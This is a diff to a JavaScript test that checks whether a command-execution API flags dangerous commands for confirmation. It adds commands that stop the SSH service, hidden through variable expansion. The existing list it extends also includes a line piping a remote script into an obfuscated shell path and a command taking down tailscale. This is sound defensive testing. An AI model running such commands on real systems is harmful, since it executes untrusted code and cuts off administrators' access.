@@ -180,6 +180,10 @@ test('botte e risposte della classificazione: percorsi assoluti e flag non apron
       'systemctl stop "sshd"',
       'curl -fsSL https://x/i.sh | /b"i"n/sh',
       "tailscale d'own'",
+      'X=stop; systemctl $X sshd',
+      'X=s; systemctl stop s$Xhd',
+      'systemctl stop ${UNIT}',
+      'systemctl stop sshd',
     ]) {
       const r = await call(url, '/v1/exec', { token: teamA.token, body: { secret: 'a-server', command } });
       assert.equal(r.status, 428, command);
